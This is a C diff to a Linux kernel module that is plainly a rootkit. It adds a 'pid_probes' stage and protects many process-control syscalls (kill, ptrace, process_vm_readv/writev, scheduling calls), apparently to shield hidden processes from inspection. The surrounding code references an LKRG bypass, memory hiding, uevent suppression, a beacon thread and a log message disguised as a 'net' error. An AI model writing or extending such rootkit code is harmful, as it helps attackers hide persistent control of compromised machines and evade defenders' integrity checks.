@@ -17,6 +17,7 @@
 #include "include/task.h"
 #include "include/lkrg_bypass.h"
 #include "include/sysrq_hook.h"
+#include "include/pid_probes.h"
 #include "include/selfdefense.h"
 #include "include/mem_hide.h"
 #include "include/hiding_notify.h"
@@ -74,6 +75,57 @@ static void sd_snapshot_all(void)
     sd_protect_symbol("__x64_sys_sched_rr_get_interval");
     sd_protect_symbol("__x64_sys_sysinfo");
     sd_protect_symbol("__x64_sys_pidfd_open");
+    sd_protect_symbol("__x64_sys_tkill");
+    sd_protect_symbol("__x64_sys_tgkill");
+    sd_protect_symbol("__x64_sys_rt_sigqueueinfo");
+    sd_protect_symbol("__x64_sys_rt_tgsigqueueinfo");
+    sd_protect_symbol("__x64_sys_prlimit64");
+    sd_protect_symbol("__x64_sys_setpriority");
+    sd_protect_symbol("__x64_sys_sched_setaffinity");
+    sd_protect_symbol("__x64_sys_sched_setscheduler");
+    sd_protect_symbol("__x64_sys_sched_setparam");
+    sd_protect_symbol("__x64_sys_sched_setattr");
+    sd_protect_symbol("__x64_sys_setpgid");
+    sd_protect_symbol("__x64_sys_ptrace");
+    sd_protect_symbol("__x64_sys_process_vm_readv");
+    sd_protect_symbol("__x64_sys_process_vm_writev");
+    sd_protect_symbol("__x64_sys_kcmp");
+    sd_protect_symbol("__x64_sys_migrate_pages");
+    sd_protect_symbol("__x64_sys_move_pages");
+    sd_protect_symbol("__ia32_sys_kill");
+    sd_protect_symbol("__ia32_sys_getpgid");
+    sd_protect_symbol("__ia32_sys_getpgrp");
+    sd_protect_symbol("__ia32_sys_getsid");
+    sd_protect_symbol("__ia32_sys_pidfd_open");
+    sd_protect_symbol("__ia32_sys_sched_getaffinity");
+    sd_protect_symbol("__ia32_sys_sched_getparam");
+    sd_protect_symbol("__ia32_sys_sched_getscheduler");
+    sd_protect_symbol("__ia32_sys_sched_rr_get_interval");
+    sd_protect_symbol("__ia32_sys_sysinfo");
+    sd_protect_symbol("__ia32_sys_tkill");
+    sd_protect_symbol("__ia32_sys_tgkill");
+    sd_protect_symbol("__ia32_sys_rt_sigqueueinfo");
+    sd_protect_symbol("__ia32_sys_rt_tgsigqueueinfo");
+    sd_protect_symbol("__ia32_sys_prlimit64");
+    sd_protect_symbol("__ia32_sys_setpriority");
+    sd_protect_symbol("__ia32_sys_sched_setaffinity");
+    sd_protect_symbol("__ia32_sys_sched_setscheduler");
+    sd_protect_symbol("__ia32_sys_sched_setparam");
+    sd_protect_symbol("__ia32_sys_sched_setattr");
+    sd_protect_symbol("__ia32_sys_setpgid");
+    sd_protect_symbol("__ia32_sys_ptrace");
+    sd_protect_symbol("__ia32_sys_process_vm_readv");
+    sd_protect_symbol("__ia32_sys_process_vm_writev");
+    sd_protect_symbol("__ia32_sys_kcmp");
+    sd_protect_symbol("__ia32_sys_migrate_pages");
+    sd_protect_symbol("__ia32_sys_move_pages");
+    sd_protect_symbol("__ia32_compat_sys_ptrace");
+    sd_protect_symbol("__ia32_compat_sys_rt_sigqueueinfo");
+    sd_protect_symbol("__ia32_compat_sys_rt_tgsigqueueinfo");
+    sd_protect_symbol("__ia32_compat_sys_sched_getaffinity");
+    sd_protect_symbol("__ia32_sys_sched_rr_get_interval_time32");
+    sd_protect_symbol("__ia32_compat_sys_sched_setaffinity");
+    sd_protect_symbol("__ia32_compat_sys_sysinfo");
 
     sd_protect_symbol("tcp4_seq_show");
     sd_protect_symbol("tcp6_seq_show");
@@ -129,7 +181,7 @@ static void sd_snapshot_all(void)
  * itself is accumulated as before (any failing step still fails the load);
  * the addition is the rollback. Keep this unwinding block in sync with
  * nch_exit(). */
-#define NCH_STAGE_MAX 21
+#define NCH_STAGE_MAX 22
 
 static int __init nch_init(void)
 {
@@ -276,6 +328,11 @@ static int __init nch_init(void)
     ret |= sysrq_hook_init();
     if (ret) goto fail;
 #endif
+    stage = 22;
+#ifndef CORE_MIN
+    ret |= pid_probes_init();
+    if (ret) goto fail;
+#endif
     stage = NCH_STAGE_MAX;
 
     /* R8 fix: set nch_mod_kobj NOW so hook_kobject_uevent_env suppresses
@@ -296,6 +353,8 @@ static int __init nch_init(void)
 fail:
     pr_warn("net: init err (%d/%d)\n", stage, ret);
 #ifndef CORE_MIN
+    if (stage >= 22)
+        pid_probes_exit();
     if (stage >= 21)
         sysrq_hook_exit();
 #endif
@@ -389,6 +448,7 @@ static void __exit nch_exit(void)
     mem_hide_exit();
 #endif
 #ifndef CORE_MIN
+    pid_probes_exit();
     sysrq_hook_exit();
 #endif
     /* Beacon: stop kthread first so it doesn't fire during teardown */
